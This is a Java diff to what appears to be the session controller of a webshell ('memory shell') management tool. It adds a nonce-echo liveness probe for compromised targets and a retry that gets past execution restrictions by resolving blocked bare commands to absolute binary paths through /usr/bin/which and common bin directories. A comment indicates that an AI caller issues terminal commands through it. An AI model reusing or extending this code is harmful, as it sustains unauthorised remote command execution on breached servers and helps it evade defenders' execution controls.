@@ -17,6 +17,15 @@ public final class SessionApi {
     private static final ConcurrentHashMap<String, Session> SESSIONS = new ConcurrentHashMap<String, Session>();
     private static final int MAX_FILE_BYTES = 2 * 1024 * 1024;
     private static final int MAX_OUTPUT_CHARS = 512 * 1024;
+    // 部分目标禁止按 PATH 解析裸命令（Cannot run program "echo": error=1,
+    // Operation not permitted），只有绝对路径可执行；Linux 探活优先用绝对路径回显器。
+    private static final String[] PROBE_ECHO_LINUX = {
+        "/bin/echo", "/usr/bin/echo", "/usr/bin/printf", "/bin/printf", "echo"
+    };
+    private static final String[] PROBE_ECHO_WINDOWS = {"echo"};
+    private static final String[] BIN_DIRS = {
+        "/usr/bin/", "/bin/", "/usr/sbin/", "/sbin/", "/usr/local/bin/"
+    };
 
     static {
         Thread reaper = new Thread(new Runnable() {
@@ -291,20 +300,31 @@ public final class SessionApi {
             s.touch();
             // 探活语义：目标失连时 payload 可能返回缓存的旧基础信息且不抛错，
             // safeBasics 又会把异常吞成空串，两者都会让上层把 200 误判为存活。
-            // 以带 nonce 的 echo 往返作为连通性判据，未回显即显式报错。
+            // 以带 nonce 的回显往返作为连通性判据，未回显即显式报错。
             String nonce = "gzprobe" + Long.toHexString(System.nanoTime());
-            String echo;
-            try {
-                echo = s.payload.execCommand("echo " + nonce);
-            } catch (Throwable e) {
-                throw Dto.bad("目标失连（" + diagnose(e) + "）");
+            String[] candidates = s.payload.isWindows() ? PROBE_ECHO_WINDOWS : PROBE_ECHO_LINUX;
+            String last = "";
+            for (String bin : candidates) {
+                String echo;
+                try {
+                    echo = s.payload.execCommand(bin + " " + nonce);
+                } catch (Throwable e) {
+                    // 抛异常通常是链路不可达或超时，换可执行路径也不会成功，直接判定失连。
+                    throw Dto.bad("目标失连（" + diagnose(e) + "）");
+                }
+                if (echo != null && echo.contains(nonce)) {
+                    Map<String, Object> result = new LinkedHashMap<String, Object>();
+                    result.put("basicsInfo", safeBasics(s.payload));
+                    return result;
+                }
+                last = echo == null ? "" : echo;
+                // 命令已真正执行但未回显 nonce（如输出被改写），换路径无意义；
+                // 只有报“无法启动程序”时才尝试下一个绝对路径候选。
+                if (!looksLikeExecFailure(last)) break;
             }
-            if (echo == null || !echo.contains(nonce)) {
-                throw Dto.bad("目标失连：探活回显未命中（目标可能已停止或内存马失效）");
-            }
-            Map<String, Object> result = new LinkedHashMap<String, Object>();
-            result.put("basicsInfo", safeBasics(s.payload));
-            return result;
+            String detail = summarize(last);
+            throw Dto.bad("目标失连：探活回显未命中（目标可能已停止、内存马失效或禁止执行探活命令"
+                    + (detail.length() == 0 ? "" : "：" + detail) + "）");
         } finally {
             s.lock.unlock();
         }
@@ -318,6 +338,10 @@ public final class SessionApi {
         try {
             s.touch();
             String output = s.payload.execCommand(command);
+            // 目标只允许绝对路径可执行文件时，裸命令会报 Cannot run program；
+            // 解析为绝对路径后重试一次，保持终端/AI 调用方式不变。
+            String resolved = retryWithAbsolutePath(s, command, output);
+            if (resolved != null) output = resolved;
             if (output != null && output.length() > MAX_OUTPUT_CHARS) {
                 output = output.substring(0, MAX_OUTPUT_CHARS) + "\n[输出已截断]";
             }
@@ -447,6 +471,61 @@ public final class SessionApi {
         } catch (Throwable e) {
             return "";
         }
+    }
+
+    private static boolean looksLikeExecFailure(String output) {
+        return output != null && output.indexOf("Cannot run program") >= 0;
+    }
+
+    private static String summarize(String text) {
+        if (text == null) return "";
+        String oneLine = text.replace('\n', ' ').replace('\r', ' ').trim();
+        return oneLine.length() > 160 ? oneLine.substring(0, 160) : oneLine;
+    }
+
+    /**
+     * 裸命令被目标拒绝（Cannot run program "xxx": error=1, Operation not permitted）时，
+     * 先经 /usr/bin/which 解析为绝对路径重试，再按常见 bin 目录逐个尝试；
+     * 返回 null 表示无需重试或全部候选失败。
+     */
+    private static String retryWithAbsolutePath(Session s, String command, String firstOutput) {
+        if (!looksLikeExecFailure(firstOutput) || s.payload.isWindows()) return null;
+        String trimmed = command.trim();
+        if (trimmed.length() == 0) return null;
+        int split = 0;
+        while (split < trimmed.length() && !Character.isWhitespace(trimmed.charAt(split))) split++;
+        String head = trimmed.substring(0, split);
+        String tail = trimmed.substring(split);
+        if (head.length() == 0 || head.indexOf('/') >= 0 || head.indexOf('\\') >= 0) return null;
+        try {
+            String which = s.payload.execCommand("/usr/bin/which " + head);
+            String resolved = firstAbsolutePath(which);
+            if (resolved != null) {
+                return s.payload.execCommand(resolved + tail);
+            }
+        } catch (Throwable ignored) {
+            // which 不可用或失败，继续按常见目录尝试。
+        }
+        for (String dir : BIN_DIRS) {
+            try {
+                String out = s.payload.execCommand(dir + head + tail);
+                if (!looksLikeExecFailure(out)) return out;
+            } catch (Throwable ignored) {
+                // 该候选路径不可用，尝试下一个目录。
+            }
+        }
+        return null;
+    }
+
+    private static String firstAbsolutePath(String output) {
+        if (output == null) return null;
+        for (String line : output.split("\\r?\\n")) {
+            String value = line.trim();
+            int sp = value.indexOf(' ');
+            if (sp >= 0) value = value.substring(0, sp);
+            if (value.startsWith("/") && !looksLikeExecFailure(value)) return value;
+        }
+        return null;
     }
 
     /** 失败诊断摘要：异常类名 + 单行截断 message，便于服务端定位（不含凭据）。 */
